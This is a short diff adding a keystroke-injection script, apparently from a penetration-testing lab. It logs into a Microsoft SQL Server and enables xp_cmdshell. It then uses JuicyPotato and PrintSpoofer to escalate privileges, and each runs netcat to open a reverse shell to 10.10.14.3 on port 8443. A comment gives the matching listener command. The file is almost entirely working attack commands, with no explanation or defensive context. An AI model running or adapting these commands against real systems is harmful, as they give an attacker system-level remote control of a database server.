@@ -1,0 +1,14 @@
+STRING mssqlclient.py sql_dev@10.129.43.30 -windows-auth
+ENTER
+DELAY 100
+STRING enable_xp_cmdshell
+ENTER
+DELAY 100
+STRING xp_cmdshell whoami
+ENTER
+STRING xp_cmdshell whomi /priv
+ENTER
+STRING xp_cmdshell c:\tools\JuicyPotato.exe -l 53375 -p c:\windows\system32\cmd.exe -a "/c c:\tools\nc.exe 10.10.14.3 8443 -e cmd.exe" -t *
+REM  sudo nc -lnvp 8443 (receive shell)
+
+STRING  xp_cmdshell c:\tools\PrintSpoofer.exe -c "c:\tools\nc.exe 10.10.14.3 8443 -e cmd"
